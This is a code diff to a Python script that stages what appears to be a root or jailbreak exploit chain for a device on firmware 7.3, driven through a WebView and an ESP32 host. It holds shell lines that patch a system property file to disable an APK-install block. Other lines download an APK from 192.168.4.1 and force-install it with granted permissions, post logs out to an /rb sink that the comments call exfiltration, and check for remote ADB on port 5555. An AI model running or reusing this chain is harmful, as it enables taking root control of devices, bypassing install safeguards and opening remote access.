@@ -355,9 +355,10 @@ def stage_fw73_variant(with_apk: bool = False) -> Path:
           "case $O in ''|*[!0-9]*) O=0;; esac",
           "if [ $O -gt 3000 ] && [ $O -lt 3600 ]; then printf 1|dd of=$F bs=1 seek=$((O+24)) conv=notrunc; fi",
           "echo FORBID=$(getprop ro.vendor.disable.forbid_installapk) > $P",
+          "i=0; until cmd package list packages >/dev/null 2>&1 || [ $i -ge 15 ]; do sleep 1; i=$((i+1)); done",
           "rm -f $L; curl -s -o $L http://192.168.4.1/launcher.apk; R=$?; chmod 644 $L 2>/dev/null",
           "S=$(wc -c < $L 2>/dev/null); echo DLRC=$R SIZE=$S >> $P",
-          "pm install -r -g $L >> $P 2>&1; R=$?; echo PMRC=$R >> $P; chmod 644 $P",
+          "R=1; i=0; while [ $R -ne 0 ] && [ $i -lt 3 ]; do pm install -r -g $L >> $P 2>&1; R=$?; i=$((i+1)); if [ $R -ne 0 ]; then sleep 2; fi; done; echo PMRC=$R >> $P; chmod 644 $P",
           "curl -s --data-binary @$P http://192.168.4.1/rb >/dev/null 2>&1",
           "if [ $R -ne 0 ]; then cmd package install -r -g -S $S < $L >> $P 2>&1; echo CMDRC=$? >> $P; chmod 644 $P; curl -s --data-binary @$P http://192.168.4.1/rb >/dev/null 2>&1; fi",
           "echo INSTALLED=$(pm path dev.vulcanlauncher 2>/dev/null | head -1) >> $P; chmod 644 $P",
@@ -377,40 +378,55 @@ def stage_fw73_variant(with_apk: bool = False) -> Path:
         # APK that would 404 from /launcher.apk.
         print("fw73: no --apk/--apk-path; keeping ADB-only rc.sh (launcher install skipped)")
 
-    # In-run diagnostics: executed by the page JS (uid 10059) while the Portal
-    # is still awake, results reported via /_report to the ESP32 serial log.
-    # 0 exit = check passed. Covers tool availability, the property offset on
-    # THIS boot, current forbid value, a plain APK download test from this
-    # ESP32, and (for launcher-patched runs) flip/install postconditions.
-    diag = '''var PMO = D + "/pm.out";
-        sync("root.tools", "wget=" + runShellCmd("test -x /system/bin/wget", tag + "TW").exit +
-             " curl=" + runShellCmd("test -x /system/bin/curl", tag + "TC").exit +
-             " nc=" + runShellCmd("test -x /system/bin/nc", tag + "TN").exit +
-             " busybox=" + runShellCmd("test -x /system/bin/busybox", tag + "TB").exit);
-        sync("root.propchk", "off3300=" + runShellCmd("test \\"$(grep -a -b -o forbid_installapk /dev/__properties__/u:object_r:vendor_audio_prop:s0 | head -1 | cut -d: -f1)\\" = \\"3300\\"", tag + "TP").exit +
-             " flip1=" + runShellCmd("test \\"$(getprop ro.vendor.disable.forbid_installapk)\\" = \\"1\\"", tag + "TF").exit +
-             " installed=" + runShellCmd("pm path dev.vulcanlauncher >/dev/null 2>&1", tag + "TI").exit);
-        sync("root.pmout", "exists=" + runShellCmd("test -s " + PMO, tag + "TPE").exit +
-             " readable=" + runShellCmd("test -r " + PMO, tag + "TPR").exit);
-        runShellCmd("curl -s --data-binary @" + PMO + " http://192.168.4.1/rb 2>/dev/null", tag + "WX");
-        runShellCmd("curl -s --data-binary @" + D + "/rc_out.txt http://192.168.4.1/rb 2>/dev/null", tag + "W2");
-        sync("root.rcout", "forbid1=" + runShellCmd("grep -q 'FORBID=1' " + PMO + " 2>/dev/null", tag + "RF").exit +
-             " pmrc0=" + runShellCmd("grep -q 'PMRC=0' " + PMO + " 2>/dev/null", tag + "RP").exit +
-             " cmdrc0=" + runShellCmd("grep -q 'CMDRC=0' " + PMO + " 2>/dev/null", tag + "RC0").exit +
-             " success=" + runShellCmd("grep -q Success " + PMO + " 2>/dev/null", tag + "RS").exit +
-             " amrc0=" + runShellCmd("grep -q 'AMRC=0' " + PMO + " 2>/dev/null", tag + "RA").exit);
-        sync("root.rcfail", "dlrc0=" + runShellCmd("grep -q 'DLRC=0' " + PMO + " 2>/dev/null", tag + "RD").exit +
-             " badsig=" + runShellCmd("grep -q BAD_SIGNATURE " + PMO + " 2>/dev/null", tag + "RB").exit +
-             " instfail=" + runShellCmd("grep -q INSTALL_FAILED " + PMO + " 2>/dev/null", tag + "RI").exit +
-             " pmerr=" + runShellCmd("grep -q 'Error:' " + PMO + " 2>/dev/null", tag + "RE").exit +
-             " failgen=" + runShellCmd("grep -q Failure " + PMO + " 2>/dev/null", tag + "RG").exit +
-             " amno=" + runShellCmd("grep -q 'does not exist' " + PMO + " 2>/dev/null", tag + "RN").exit);
-        /* USB ADB setup'''
+    # Write rc.sh in chunks: runShellCmd truncates at 0x700 chars, and the
+    # launcher rc.sh (wait/retry lines) can exceed that in a single printf.
+    rc_chunk_new = r'''        var rcParts = [], rcCur = "/system/bin/toybox printf '%s\\n'";
+        for (var ri = 0; ri < rcLines.length; ri++) {
+          var rq = " '" + rcLines[ri].replace(/'/g, "'\\''") + "'";
+          if (rcCur.length + rq.length > 1700) {
+            rcParts.push(rcCur);
+            rcCur = "/system/bin/toybox printf '%s\\n'";
+          }
+          rcCur += rq;
+        }
+        rcParts.push(rcCur);
+        var rcRes = null;
+        for (var pi = 0; pi < rcParts.length; pi++) {
+          rcRes = runShellCmd(rcParts[pi] + (pi ? " >> " : " > ") + D + "/rc.sh", tag + "RC" + pi);
+          if (!rcRes || rcRes.err || rcRes.exit !== 0) break;
+        }
+        if (rcRes && !rcRes.err && rcRes.exit === 0)
+          rcRes = runShellCmd("chmod 755 " + D + "/rc.sh", tag + "RCX");
+        sync("root.rc", "wrote=" + (rcRes ? (rcRes.exit + "_" + rcRes.size) : "null"));
+'''
+    rtext, n = re.subn(r"\n        var rcWrite = .*?sync\(\"root\.rc\".*?\);\n",
+                       lambda _m: "\n" + rc_chunk_new, rtext, count=1, flags=re.S)
+    if n != 1:
+        sys.exit("rcWrite block not found in 7_3_0_WIP/root_adb.js")
+    print("fw73: rc.sh writer chunked (runShellCmd 0x700 limit)")
+
     if with_apk:
-        if "/* USB ADB setup" not in rtext:
-            sys.exit("USB ADB setup anchor not found in 7_3_0_WIP/root_adb.js")
-        rtext = rtext.replace("/* USB ADB setup", diag, 1)
-        print("fw73: injected in-run diagnostics (root.tools/propchk/pmout/rcout/rcfail)")
+        # Slim post-launch JS: rc.sh already installs/opens Vulcan, re-arms
+        # ADB and exfiltrates pm.out/rc_out via /rb. Cutting the ~60
+        # post-exploit runShellCmd diagnostics reduces GPU/WebView stress
+        # (the WebView often freezes on "Jailbreaking" after the exploit).
+        slim = '''/* Slim post-launch: rc.sh (root child) handles Vulcan, ADB re-arm and
+           /rb telemetry. Keep JS work minimal so the WebView survives. */
+        runShellCmd("sleep 12", tag + "W");
+        var mS2 = runShellCmd("grep -q S2 " + D + "/rb.log 2>/dev/null", tag + "MS");
+        var mFK = runShellCmd("grep -q FK " + D + "/rb.log 2>/dev/null", tag + "MFK");
+        var mSID = runShellCmd("grep -q SID " + D + "/rb.log 2>/dev/null", tag + "MI");
+        var pRC0 = runShellCmd("grep -q 'uid=0' " + D + "/rc_out.txt 2>/dev/null", tag + "P0");
+        var pOK = runShellCmd("grep -q 'Success' " + D + "/pm.out 2>/dev/null", tag + "PS");
+        var pPort = runShellCmd("getprop service.adb.tcp.port | grep -q 5555", tag + "PP");
+        sync("root.markers", "s2=" + mS2.exit + " fk=" + mFK.exit + " sid=" + mSID.exit +
+             " uid0=" + pRC0.exit + " success=" + pOK.exit + " port=" + pPort.exit);
+'''
+        rtext, n = re.subn(r"/\* Poll: wait for DEX stage2.*?sync\(\"root\.usbadb\",[^;]*\);\n",
+                           lambda _m: slim, rtext, count=1, flags=re.S)
+        if n != 1:
+            sys.exit("post-launch diagnostics block not found in 7_3_0_WIP/root_adb.js")
+        print("fw73: slim post-launch diagnostics (rc.sh /rb telemetry is primary)")
 
     # Diagnostic exfil target: Windows hotspot -> this ESP32 (see /rb sink).
     rtext, n = re.subn(r"http://192\.168\.137\.1:80/rb",
